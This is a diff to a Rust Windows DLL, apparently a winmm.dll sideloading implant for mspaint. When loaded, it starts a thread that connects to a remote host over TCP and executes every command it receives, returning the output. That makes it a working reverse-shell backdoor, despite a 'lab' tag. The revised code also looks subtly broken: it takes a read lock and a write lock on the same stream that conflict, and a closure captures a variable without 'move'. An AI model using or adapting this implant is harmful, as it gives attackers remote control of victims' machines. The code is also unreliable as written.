@@ -4,19 +4,24 @@
 
 #![allow(non_snake_case)]
 #![cfg(windows)]
+use shlex;
+use std::cell::{Cell, RefCell};
 use std::ffi::c_void;
-use std::fs;
 use std::io::{Read, Write};
+use std::mem::MaybeUninit;
 use std::net::{TcpStream, ToSocketAddrs};
-use std::thread;
+use std::process::{Command, exit};
+use std::sync::{Arc, LazyLock, Mutex, RwLock};
 use std::time::Duration;
+use std::{fs, thread};
 
 use windows_sys::Win32::Foundation::HINSTANCE;
 use windows_sys::Win32::System::LibraryLoader::DisableThreadLibraryCalls;
 use windows_sys::Win32::System::SystemServices::DLL_PROCESS_ATTACH;
-use windows_sys::Win32::System::Threading::CreateThread;
 
 const MARK: &str = "CAND:mspaint_winmm:";
+
+static STREAM: LazyLock<RwLock<Option<TcpStream>>> = LazyLock::new(|| RwLock::default());
 
 // --- Helpers ---
 
@@ -44,9 +49,17 @@ fn run_and_reply_command(cmd: String) -> String {
     let tmp_dir = ".\\tmp";
     let _ = fs::create_dir_all(tmp_dir);
 
-    let output = execute::shell(cmd).output();
+    let Some(lex) = shlex::split(&cmd) else {
+        return format!("{}ERROR: {}", MARK, "invalid command");
+    };
 
-    match output {
+    let Some((bin, args)) = lex.split_first() else {
+        return format!("{}ERROR: {}", MARK, "invalid command");
+    };
+
+    let output = Command::new(bin).args(args).output();
+
+    let reply = match output {
         Ok(o) => {
             let mut result = String::from(MARK);
             result.push_str(&String::from_utf8_lossy(&o.stdout));
@@ -55,7 +68,17 @@ fn run_and_reply_command(cmd: String) -> String {
             result
         }
         Err(e) => format!("{}ERROR: {}", MARK, e),
-    }
+    };
+
+    reply
+}
+
+fn run_and_reply_command_stream(cmd: String) -> bool {
+    let reply = run_and_reply_command(cmd);
+    return send_all(
+        &mut STREAM.write().unwrap().as_mut().unwrap(),
+        &reply.into_bytes(),
+    );
 }
 
 fn bridge_session() {
@@ -86,34 +109,37 @@ fn bridge_session() {
         }
     };
 
-    let mut stream = match TcpStream::connect(socket_addr) {
-        Ok(s) => s,
-        Err(e) => {
-            eprintln!("Connect failed: {}", e);
+    {
+        let mut stream = match TcpStream::connect(socket_addr) {
+            Ok(s) => s,
+            Err(e) => {
+                eprintln!("Connect failed: {}", e);
+                return;
+            }
+        };
+        // Greet
+        if !send_all(&mut stream, b"ocbridge-lab-2026\n") {
             return;
         }
-    };
-
-    // Greet
-    if !send_all(&mut stream, b"ocbridge-lab-2026\n") {
-        return;
+        *STREAM.write().unwrap() = Some(stream);
     }
 
     // Serve commands
-    let mut cmd = vec![0u8; 0x1000000];
+    let mut cmd_buf = vec![0u8; 0x1000000];
     loop {
-        let size = match stream.read(&mut cmd) {
-            Ok(0) => return,
+        // stream.read blocks until a new request is ready.
+        let size = match STREAM.read().unwrap().as_ref().unwrap().read(&mut cmd_buf) {
+            Ok(0) => continue,
             Ok(n) => n,
             Err(_) => return,
         };
-        let cmd_str = String::from_utf8_lossy(&cmd[..size]).into_owned();
-        let cmd_str = cmd_str.trim_end_matches(['\r', '\n']).to_string();
 
-        let reply = run_and_reply_command(cmd_str);
-        if !send_all(&mut stream, reply.as_bytes()) {
-            return;
-        }
+        let cmd_str = {
+            let lossy = String::from_utf8_lossy(&cmd_buf[..size]).into_owned();
+            lossy.trim_end_matches(['\r', '\n']).to_string()
+        };
+
+        thread::spawn(|| run_and_reply_command_stream(cmd_str));
     }
 }
 
@@ -124,22 +150,13 @@ pub extern "system" fn DllMain(inst: HINSTANCE, reason: u32, _reserved: *mut c_v
     };
     unsafe {
         DisableThreadLibraryCalls(inst);
-        CreateThread(
-            core::ptr::null(),
-            0,
-            Some(worker_thread),
-            core::ptr::null(),
-            0,
-            core::ptr::null_mut(),
-        )
     };
-    unsafe extern "system" fn worker_thread(_: *mut c_void) -> u32 {
-        // Worker loop: one session at a time, 2s pause between attempts
+    thread::spawn(|| {
         loop {
             bridge_session();
-            thread::sleep(Duration::from_secs(2));
+            let _ = win_msgbox::information::<win_msgbox::Okay>("I will reconnect!").show();
         }
-    }
+    });
     return 1;
 }
 
